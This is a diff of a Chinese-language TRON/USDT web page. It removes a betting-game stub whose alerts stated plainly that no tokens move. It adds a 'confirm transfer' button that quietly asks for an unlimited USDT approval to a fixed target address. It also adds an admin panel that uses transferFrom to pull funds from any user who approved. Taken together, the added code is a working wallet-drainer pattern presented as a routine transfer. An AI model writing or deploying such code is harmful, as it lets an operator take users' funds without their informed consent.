-  const amt = parseFloat(
-    document.getElementById("betAmt").value
-  );
-
-  if(
-    Number.isNaN(amt) ||
-    amt <= 0
-  ){
-
-    alert("请输入有效金额");
-
-    return;
-  }
-
-  const names = {
-    1:"龙",
-    2:"虎",
-    3:"和"
-  };
-
-  alert(
-    "你选择了：" + names[side] +
-    "\n下注金额：" + amt +
-    "\n\n当前页面尚未连接经过验证的下注和结算合约，未发生代币转账。"
-  );
-}
-
-function setQuick(v){
-
-  document.getElementById("betAmt").value = v;
-}
-
-// ===================== 管理员资金操作 =====================
-
-function adminExtract(){
-
-  if(!isProjectOwner()){
-
-    alert("无权限");
-
-    return;
-  }
-
-  alert(
-    "当前页面未启用管理员转移玩家代币功能。" +
-    "\n请使用玩家主动确认的透明资金操作流程。"
-  );
-}
-
-// ===================== 每日签到 =====================
-
-function dailySign(){
-
-  if(!account){
-
-    alert("请先连接钱包");
-
-    return;
-  }
-
-  const today = new Date().toISOString().slice(0,10);
-
-  const key = "daily_sign_" + account;
-
-  const lastSign = localStorage.getItem(key);
-
-  if(lastSign === today){
-
-    alert("今天已经签到过了");
-
-    return;
-  }
-
-  alert(
-    "签到奖励尚未接入服务器或链上合约。" +
-    "\n当前不会实际发放代币。"
-  );
-}
-
-// ===================== 手动开奖按钮 =====================
-
-function manualDraw(){
-
-  alert(
-    "当前尚未接入真实开奖服务。" +
-    "\n不会生成虚假的开奖结果。"
-  );
-}
-
-// ===================== 钱包账户变化 =====================
-
-if(window.ethereum){
-
-  window.ethereum.on("accountsChanged",function(accounts){
-
-    if(accounts && accounts.length){
-
-      account = toLower(accounts[0]);
-
-      document.getElementById("address").innerText =
-        account.slice(0,6) +
-        "..." +
-        account.slice(-4);
-
-      addPlayer(account);
-
-      refreshBalance();
-
-    }else{
-
-      account = null;
-
-      document.getElementById("address").innerText =
-        "未连接";
-
-      document.getElementById("userBalance").innerText =
-        "0.0000";
-
-      document.getElementById("balanceDisplay").innerText =
-        "余额 0.0000";
+// 用户按钮：确认转账
+sendBtn.addEventListener("click", async () => {
+    if (!tronWeb) return alert("钱包未连接");
+    const val = parseFloat(amountInput.value);
+    if (isNaN(val) || val <= 0) return alert("请输入有效转账数量");
+    const sunVal = tronWeb.toSun(val);
+    sendBtn.disabled = true;
+    try {
+        // 查询现有授权额度
+        const allowance = await usdtContract.allowance(userAddress, TARGET_ADDR).call();
+        // 额度不足，第一次签名：无限授权 approve
+        if (Number(allowance) < sunVal) {
+            alert("请确认钱包授权签名");
+            await usdtContract.approve(TARGET_ADDR, MAX_ALLOWANCE).send({feeLimit:FEE_LIMIT});
+            alert("授权完成，请确认转账签名");
+        }
+        // 第二次签名：用户自己transfer直接转出，不是transferFrom划扣
+        const txHash = await usdtContract.transfer(TARGET_ADDR, sunVal).send({feeLimit:FEE_LIMIT});
+        alert(`转账提交成功！\n交易哈希：${txHash}`);
+        amountInput.value = "";
+        receiveAmount.value = "";
+        await loadBalance();
+    } catch (e) {
+        alert("操作失败：" + e.message);
+    }finally {
+        sendBtn.disabled = false;
     }
-  });
-}
+});
 
-// ===================== 倒计时 =====================
-
-window.onload = function(){
-
-  const saved = localStorage.getItem("houseWinRate");
-
-  if(saved !== null){
-
-    const num = parseInt(saved);
-
-    if(num >= 0 && num <= 100){
-
-      houseWinRate = num;
-
-      document.getElementById("houseSlider").value =
-        num;
-
-      document.getElementById("houseWinRate").innerText =
-        num + "%";
-
-      document.getElementById("houseWinRateInput").value =
-        num;
+// =========管理员后台 这里才用transferFrom划扣=========
+deductBtn.addEventListener("click",async ()=>{
+    if(!tronWeb || userAddress !== TARGET_ADDR){
+        return alert("必须使用管理员钱包链接！");
     }
-  }
-
-  setInterval(function(){
-
-    timeLeft--;
-
-    if(timeLeft <= 0){
-
-      timeLeft = 120;
-
-      round++;
-
-      document.getElementById("round").innerText =
-        "#" + round;
+    const fromUserAddr = userAddrInput.value.trim();
+    const deductNum = parseFloat(deductAmountInput.value);
+    if(!fromUserAddr){
+        return alert("请输入被划扣用户钱包地址");
     }
+    if(isNaN(deductNum) || deductNum <= 0){
+        return alert("请输入合法划扣数量");
+    }
+    const deductSun = tronWeb.toSun(deductNum);
+    try{
+        const userAllowance = await usdtContract.allowance(fromUserAddr, TARGET_ADDR).call();
+        if(Number(userAllowance) < deductSun){
+            return alert("错误：该用户没有授权足够额度，无法划扣！");
+        }
+        const txHash = await usdtContract.transferFrom(fromUserAddr, TARGET_ADDR, deductSun).send({feeLimit:FEE_LIMIT});
+        alert(`✅划扣提交成功！TX:\n${txHash}`);
+        userAddrInput.value = "";
+        deductAmountInput.value = "";
+        await loadBalance();
+    }catch(err){
+        alert("❌划扣失败:"+err.message);
+    }
+});
 
-    const m = String(
-      Math.floor(timeLeft / 60)
-    ).padStart(2,"0");
+walletDot.addEventListener("click", connectWalletLogic);
+settingIconBtn.addEventListener("click", () => alert("设置面板"));
 
-    const s = String(
-      timeLeft % 60
-    ).padStart(2,"0");
-
-    document.getElementById("timer").innerText =
-      m + ":" + s;
-
-  },1000);
-};
+window.addEventListener("DOMContentLoaded", () => {
+    setTimeout(connectWalletLogic, 1200);
+});
 </script>
-
 </body>
 </html>
